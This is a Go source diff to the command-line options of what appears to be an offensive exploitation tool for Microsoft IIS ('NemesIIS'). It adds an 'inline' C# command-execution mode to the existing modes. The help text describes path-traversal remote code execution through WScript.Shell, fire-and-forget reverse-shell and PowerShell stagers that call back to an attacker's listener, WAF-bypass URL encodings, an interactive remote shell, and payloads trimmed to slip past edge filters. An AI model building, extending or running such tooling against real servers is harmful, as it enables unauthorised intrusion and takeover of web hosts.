@@ -73,7 +73,7 @@ type arguments struct {
 	NemesBasePath     string   `arg:"--nemesiis-base-path" help:"NemesIIS application virtual directory (default /). Set for child apps (e.g. /owa/auth)" placeholder:"PATH" default:"/"`
 	NemesDots         int      `arg:"--nemesiis-dots" help:"number of '...' traversal segments for the NemesIIS universal technique; must be >= depth from webroot back to C:\\ (raise for deep webroots)" placeholder:"N" default:"8"`
 	NemesMaxSegment   int      `arg:"--nemesiis-max-segment" help:"http.sys UrlSegmentMaxLength for NemesIIS (default 260); raise only if the target changed that registry value" placeholder:"N" default:"260"`
-	NemesExec         string   `arg:"--nemesiis-exec" help:"NemesIIS --cmd execution mode: temp (default, two requests: runs the command and captures stdout+stderr via %TEMP% files) | shell (one request, WScript.Shell.Exec reflects stdout in the response body, no disk artifacts, stdout only) | psi (one request, both stdout AND stderr in the response body split by byte 0x01, no disk artifacts) | stage (fire-and-forget: WScript.Shell.Run with waitOnReturn=False, returns immediately; captures no output, for reverse-shell / PowerShell stagers whose callback goes to your listener)" placeholder:"MODE" default:"temp"`
+	NemesExec         string   `arg:"--nemesiis-exec" help:"NemesIIS --cmd execution mode: temp (default, VB, 2 requests, captures stdout+stderr via %TEMP%) | shell (VB/csharp, 1 request, stdout in body, no disk) | psi (VB, 1 request, stdout+stderr concatenated, needs raised --nemesiis-max-segment) | stage (VB, fire-and-forget WScript.Shell.Run, no output capture) | inline (csharp-only, command EMBEDDED in the payload instead of a request header — ~13 bytes smaller, for targets whose edge rejects shell's 218 bytes but accepts ~205 bytes for short commands)" placeholder:"MODE" default:"temp"`
 	NemesShell        bool     `arg:"--nemesiis-shell" help:"NemesIIS interactive REPL shell: reads commands from stdin, executes each via the configured --nemesiis-exec mode, prints the output. On the FIRST command, sweeps the full candidate list to find a working landing page; later commands reuse it, so each follow-up is 1-2 requests instead of ~60. Ctrl-D (EOF) to exit. Requires --nemesiis" default:"false"`
 	NemesURLStyle     string   `arg:"--nemesiis-url-style" help:"NemesIIS universal-technique URL shape, for WAF bypass: plain (default, 'Windows/WinSxS/') | case (mixed-case 'WiNdOwS/WiNsXs/') | backslash ('Windows\\WinSxS\\') | combo (both) | sweep (try every style per candidate; 4× requests). HTTP.sys normalises these server-side, so the exploit still lands; only the bytes a WAF regexes on change" placeholder:"MODE" default:"plain"`
 	NemesStopOnFirst  bool     `arg:"--nemesiis-stop-on-first" help:"NemesIIS: stop after the first candidate fails instead of trying the rest of the WinSxS list" default:"false"`
@@ -475,15 +475,15 @@ func Run() {
 			p.Fail("--nemesiis-technique " + args.NemesTechnique + " also requires --nemesiis-page (e.g. /v.aspx)")
 		}
 		switch args.NemesExec {
-		case "", "temp", "shell", "psi", "stage":
+		case "", "temp", "shell", "psi", "stage", "inline":
 		default:
-			p.Fail("nemesiis-exec must be one of: temp, shell, psi, stage")
+			p.Fail("nemesiis-exec must be one of: temp, shell, psi, stage, inline")
 		}
 		if args.NemesTechnique == "csharp" && (args.NemesExec == "temp" || args.NemesExec == "") {
-			// The temp mode's spawn/read payloads are VB; they don't compile as C#.
-			// The csharp technique currently only supports the single-request exec
-			// modes (which reuse the C# payload family via nemesBuildCSharpSegment).
-			p.Fail("nemesiis-technique csharp requires --nemesiis-exec shell|psi|stage (temp mode is VB-only)")
+			p.Fail("nemesiis-technique csharp requires --nemesiis-exec shell|psi|stage|inline (temp mode is VB-only)")
+		}
+		if args.NemesExec == "inline" && args.NemesTechnique != "csharp" && args.NemesTechnique != "auto" {
+			p.Fail("nemesiis-exec inline is csharp-only (no VB inline form); pass --nemesiis-technique csharp or leave it on auto")
 		}
 		switch args.NemesURLStyle {
 		case "", "plain", "case", "backslash", "combo", "sweep":
